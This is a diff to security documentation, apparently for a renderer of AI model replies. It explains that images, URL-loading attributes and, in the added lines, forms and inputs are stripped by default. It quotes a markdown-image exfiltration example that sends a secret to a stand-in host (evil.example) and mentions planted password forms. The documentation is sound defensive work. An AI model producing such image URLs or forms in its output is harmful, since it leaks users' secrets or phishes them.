@@ -963,7 +963,10 @@ including an image whose URL carries data out of the page the moment it shows
 (`![](https://evil.example/?d=<secret>)`, "markdown image exfiltration"). So by
 default **nothing in a rendered message loads a URL by itself**: images show as
 their alt text, and `style` attributes and tags, `srcset`, media, SVG images and
-image inputs are stripped. Links get `rel="noopener noreferrer"`.
+image inputs are stripped. Links get `rel="noopener noreferrer"`. A reply can't
+collect input either: forms and their controls (`form`, `textarea`, `select`,
+text inputs…) are removed and their text kept, so a planted "re-enter your
+password" form can't post anything anywhere. Markdown task-list checkboxes stay.
 
 If your replies genuinely need pictures, opt in and allowlist where they may
 come from:
